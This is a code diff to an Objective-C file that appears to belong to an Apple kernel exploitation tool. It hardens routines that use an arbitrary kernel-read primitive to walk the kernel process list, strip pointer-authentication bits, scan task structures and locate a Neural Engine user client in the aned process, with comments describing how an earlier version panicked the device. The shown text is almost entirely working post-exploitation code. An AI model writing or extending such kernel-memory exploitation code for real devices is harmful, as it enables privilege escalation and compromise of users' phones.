@@ -1184,8 +1184,21 @@ static uint64_t RouteBStripPAC(uint64_t value) {
 }
 
 static BOOL RouteBIsKernelVA(uint64_t value) {
-    return (value & 0xffff000000000000ULL) == 0xffff000000000000ULL &&
-           (value & 0x0000ffffffffffffULL) != 0;
+    if ((value & 0xffff000000000000ULL) != 0xffff000000000000ULL) return NO;
+    if ((value & 0x0000ffffffffffffULL) != 0) return YES;
+    return NO;
+}
+
+// Law 2 (panic 162944): a torn/PAC-garbage next pointer
+// (0xffffe0eb00190200) passed the top-16-bits check, the carrier read
+// hung on it, and the ~26 s teardown fuse panicked inside
+// copy_validate_kernel_addr. Every pointer the carrier follows must also
+// sit in the platform kernel/heap band: bits 32-47 in [0xfd00, 0xfeff]
+// (image 0xfe00..0xfe49, heap observed up to 0xfe3a).
+static BOOL RouteBPointerPlausible(uint64_t value) {
+    if (!RouteBIsKernelVA(value)) return NO;
+    uint64_t band = (value >> 32) & 0xffffULL;
+    return band >= 0xfd00 && band <= 0xfeff;
 }
 
 static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
@@ -1210,6 +1223,24 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
     return RouteBStripPAC(word);
 }
 
+// Law-2 gated list advance: read entry->p_list.next, strip, and only
+// follow it if it is a plausible kernel/heap pointer; otherwise bail the
+// walk with a breadcrumb instead of hanging the carrier on garbage
+// (panic 162944).
+- (uint64_t)routeBNextProc:(uint64_t)entry head:(uint64_t)head tag:(NSString *)tag {
+    uint64_t raw = 0;
+    [self routeBReadQword:entry + kRouteBProcListOff value:&raw];
+    uint64_t next = RouteBStripPAC(raw);
+    if (!next || next == entry) return 0;
+    if (!RouteBPointerPlausible(next)) {
+        [self emit:[NSString stringWithFormat:
+            @"ROUTE-B %@ BAIL implausible next raw=%@ at proc=%@",
+            tag, KRWHex64(raw), KRWHex64(entry)]];
+        return 0;
+    }
+    return next;
+}
+
 // Scan one task's field window for an ANE user client. Returns the user
 // client object VA, or 0.
 - (uint64_t)routeBScanTaskForANEClient:(uint64_t)task
@@ -1232,7 +1263,7 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
     }
     for (NSUInteger off = 0; off <= 0x200; off += 8) {
         uint64_t ptr = [self routeBReadStrip:task + off];
-        if (!RouteBIsKernelVA(ptr)) continue;
+        if (!RouteBPointerPlausible(ptr)) continue;
         uint64_t v0 = 0, v18 = 0;
         [self routeBReadQword:ptr value:&v0];
         [self routeBReadQword:ptr + 0x18 value:&v18];
@@ -1394,9 +1425,8 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
             if (anedHere) break;
         }
         if (anedProc) break;
-        uint64_t next = [self routeBReadStrip:entry + kRouteBProcListOff];
-        if (!next) next = [self routeBReadStrip:entry + kRouteBProcListOff];
-        if (next == entry) break;
+        uint64_t next = [self routeBNextProc:entry head:head tag:tag];
+        if (!next) break;
         entry = next;
         procCount += 1;
         if ((procCount & 31) == 0) {
@@ -1459,8 +1489,8 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
                     }
                 }
                 if (anedProc) break;
-                uint64_t next = [self routeBReadStrip:entry + kRouteBProcListOff];
-                if (next == entry) break;
+                uint64_t next = [self routeBNextProc:entry head:head tag:tag];
+                if (!next) break;
                 entry = next;
                 matched += 1;
             }
@@ -1506,7 +1536,7 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
             }
         }
         uint64_t task = [self routeBReadStrip:anedProc + kRouteBProcTaskOff];
-        if (RouteBIsKernelVA(task)) {
+        if (RouteBPointerPlausible(task)) {
             uc = [self routeBScanTaskForANEClient:task tag:tag verbose:YES];
         }
         if (!uc) {
@@ -1514,7 +1544,7 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
             NSUInteger sweepStart = mach_absolute_time();
             for (NSUInteger off = 0; off <= 0x400 && !uc; off += 8) {
                 uint64_t ptr = [self routeBReadStrip:anedProc + off];
-                if (!RouteBIsKernelVA(ptr)) continue;
+                if (!RouteBPointerPlausible(ptr)) continue;
                 if (ptr == anedProc) continue;
                 uc = [self routeBScanTaskForANEClient:ptr tag:tag verbose:YES];
                 if (uc) {
@@ -1540,7 +1570,7 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
         while (entry && entry != head && scanned < 4096) {
             uint64_t task =
                 [self routeBReadStrip:entry + kRouteBProcTaskOff];
-            if (RouteBIsKernelVA(task)) {
+            if (RouteBPointerPlausible(task)) {
                 scanned += 1;
                 uc = [self routeBScanTaskForANEClient:task tag:tag verbose:NO];
                 if (uc) {
@@ -1550,8 +1580,8 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
                     break;
                 }
             }
-            uint64_t next = [self routeBReadStrip:entry + kRouteBProcListOff];
-            if (next == entry) break;
+            uint64_t next = [self routeBNextProc:entry head:head tag:tag];
+            if (!next) break;
             entry = next;
             if (BulkElapsedMilliseconds(passStart) > 18000) {
                 [self emit:[NSString stringWithFormat:
